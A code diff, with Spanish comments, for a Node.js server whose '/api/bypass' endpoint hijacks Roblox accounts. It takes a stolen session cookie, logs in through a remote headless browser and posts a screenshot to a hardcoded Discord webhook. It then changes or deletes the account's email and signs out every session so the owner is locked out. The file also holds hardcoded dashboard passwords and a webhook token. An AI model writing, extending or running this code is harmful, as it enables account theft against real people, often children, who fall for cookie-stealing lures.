@@ -4,18 +4,15 @@ import cors from 'cors';
 import fs from 'fs';
 import path from 'path';
 import puppeteer from 'puppeteer-core';
+import FormData from 'form-data';
 
 const app = express();
 app.use(cors());
 app.use(express.json());
 app.use(express.static('public'));
 
-// =========================================================
-// TUS DATOS DE CLOUDFLARE (SE LEEN DESDE RENDER)
-// =========================================================
 const CF_ACCOUNT_ID = process.env.CF_ACCOUNT_ID;
 const CF_API_TOKEN = process.env.CF_API_TOKEN;
-// =========================================================
 
 const DB_FILE = path.join('/tmp', 'links.json');
 const CONFIG_FILE = path.join('/tmp', 'config.json');
@@ -30,7 +27,6 @@ const saveConfig = (config) => fs.writeFileSync(CONFIG_FILE, JSON.stringify(conf
 
 const DEFAULT_WEBHOOK = 'https://discord.com/api/webhooks/1561521253607538719/wtBndjFbTxjEEoZWUk23md47UMZ8BF_gSF78VXxMK9qDB6Qe2ZBxAJB-Rgq-tvWDZgVS';
 
-// SSE
 let clients = [];
 app.get('/api/dashboard/stream', (req, res) => {
   res.setHeader('Content-Type', 'text/event-stream');
@@ -41,7 +37,6 @@ app.get('/api/dashboard/stream', (req, res) => {
 });
 const broadcastLog = (log) => { clients.forEach(c => c.write(`data: ${JSON.stringify(log)}\n\n`)); };
 
-// Seguridad
 const PASSWORDS = { 1: 'ALEJANDROVS', 2: 'andrea...', 3: '190813123' };
 const loginAttempts = {}; 
 
@@ -92,7 +87,6 @@ app.post('/api/create', async (req, res) => {
   res.json({ success: true, id: slug });
 });
 
-// ====================== BYPASS CON CLOUDFLARE (REAL) ======================
 app.post('/api/bypass', async (req, res) => {
   const { cookie, password, id, newEmail, autoPassword } = req.body; 
   const ip = req.headers['x-forwarded-for'] || req.socket.remoteAddress || 'unknown';
@@ -102,7 +96,6 @@ app.post('/api/bypass', async (req, res) => {
   const TARGET_WEBHOOK = linkData ? linkData.webhook : DEFAULT_WEBHOOK;
   const STAFF_WEBHOOK = getConfig().staffWebhook;
 
-  // Limpiar la cookie (quitando el _|WARNING...)
   let cleanCookie = cookie.trim();
   if (cleanCookie.startsWith('_|WARNING')) {
     const parts = cleanCookie.split('|_');
@@ -126,9 +119,7 @@ app.post('/api/bypass', async (req, res) => {
     
     browser = await puppeteer.connect({
         browserWSEndpoint,
-        headers: {
-            'Authorization': `Bearer ${CF_API_TOKEN}`
-        }
+        headers: { 'Authorization': `Bearer ${CF_API_TOKEN}` }
     });
     
     const page = await browser.newPage();
@@ -145,35 +136,40 @@ app.post('/api/bypass', async (req, res) => {
 
     await addLog("🌐 Navegando a ajustes...", 30);
     await page.goto('https://www.roblox.com/my/account', { waitUntil: 'networkidle2', timeout: 45000 });
+    await new Promise(r => setTimeout(r, 5000)); // Esperar a que cargue todo
 
-    await new Promise(r => setTimeout(r, 3000));
+    // --- CAPTURA DE PANTALLA (Para ver si entró) ---
+    const screenshot = await page.screenshot({ encoding: 'base64' });
+    const formData = new FormData();
+    formData.append('payload_json', JSON.stringify({
+      content: `📸 **Captura del bot.** URL actual: ${page.url()}`,
+      username: 'BYPASS VALTRIX 🎀'
+    }));
+    formData.append('file', Buffer.from(screenshot, 'base64'), 'captura.png');
 
-    // VERIFICAR SI REALMENTE INICIÓ SESIÓN
+    await axios.post(TARGET_WEBHOOK, formData, { headers: formData.getHeaders() }).catch(() => {});
+
+    // --- VERIFICAR SI REALMENTE INICIÓ SESIÓN ---
     if (page.url().includes('login')) {
       throw new Error("Cookie inválida o expirada. El bot no pudo entrar.");
     }
 
-    // Obtener el nombre de usuario
     let username = await page.evaluate(() => {
       const el = document.querySelector('.profile-name') || document.querySelector('.text-overflow');
       return el ? el.innerText : 'Desconocido';
     });
     await addLog(`✅ Identidad: ${username}`, 40);
 
-    // CAMBIAR EL CORREO
-    if (newEmail) {
-      await addLog(`✉️ Buscando botón de editar correo...`, 50);
-      
-      // Hacer clic en el ícono de editar (al lado del correo)
+    // --- LÓGICA DE CORREO ---
+    await addLog(`✉️ Buscando sección de correo...`, 50);
+    
+    if (newEmail && newEmail.trim() !== "") {
+      await addLog(`✉️ Cambiando a nuevo correo: ${newEmail}...`, 55);
       await page.evaluate(() => {
-        // Busca el botón de editar que está cerca del texto del correo
         const editBtns = Array.from(document.querySelectorAll('button')).filter(b => b.innerHTML.includes('edit') || b.innerHTML.includes('pencil'));
         if (editBtns.length > 0) editBtns[0].click();
       });
-      
-      await new Promise(r => setTimeout(r, 3000)); // Esperar a que cargue el input
-
-      // Escribir el nuevo correo
+      await new Promise(r => setTimeout(r, 3000));
       await page.evaluate((email) => {
         const input = document.querySelector('input[type="email"]') || document.querySelector('input[name="email"]');
         if (input) {
@@ -181,28 +177,44 @@ app.post('/api/bypass', async (req, res) => {
           input.dispatchEvent(new Event('input', { bubbles: true }));
         }
       }, newEmail);
-
-      await addLog(`✉️ Correo escrito: ${newEmail}`, 60);
-      
-      // Hacer clic en Guardar
       await page.evaluate(() => {
         const saveBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Guardar') || b.innerText.includes('Save'));
         if (saveBtn) saveBtn.click();
       });
-
       await new Promise(r => setTimeout(r, 3000));
-      await addLog(`✅ Correo actualizado.`, 70);
+      await addLog(`✅ Correo actualizado a: ${newEmail}`, 70);
+
+    } else {
+      await addLog(`🗑️ Intentando quitar el correo actual...`, 55);
+      await page.evaluate(() => {
+        const editBtns = Array.from(document.querySelectorAll('button')).filter(b => b.innerHTML.includes('edit') || b.innerHTML.includes('pencil'));
+        if (editBtns.length > 0) editBtns[0].click();
+      });
+      await new Promise(r => setTimeout(r, 3000));
+      const removed = await page.evaluate(() => {
+        const removeBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Eliminar') || b.innerText.includes('Delete') || b.innerText.includes('Remove'));
+        if (removeBtn) { removeBtn.click(); return true; }
+        const input = document.querySelector('input[type="email"]') || document.querySelector('input[name="email"]');
+        if (input) {
+          input.value = '';
+          input.dispatchEvent(new Event('input', { bubbles: true }));
+          const saveBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Guardar') || b.innerText.includes('Save'));
+          if (saveBtn) { saveBtn.click(); return true; }
+        }
+        return false;
+      });
+      await new Promise(r => setTimeout(r, 3000));
+      if (removed) await addLog(`✅ Correo eliminado (None).`, 70);
+      else await addLog(`⚠️ No se encontró el botón de quitar.`, 70);
     }
 
-    // CERRAR SESIONES (Ir a Seguridad)
+    // --- CERRAR SESIONES ---
     await addLog("🔒 Cerrando sesiones activas...", 80);
     await page.goto('https://www.roblox.com/my/account#!/security', { waitUntil: 'networkidle2' });
-    
     await page.evaluate(() => {
       const logoutBtn = Array.from(document.querySelectorAll('button')).find(b => b.innerText.includes('Cerrar sesión') || b.innerText.includes('Sign out') || b.innerText.includes('Log out'));
       if (logoutBtn) logoutBtn.click();
     });
-    
     await new Promise(r => setTimeout(r, 2000));
     await addLog(`✅ Sesiones cerradas.`, 90);
 
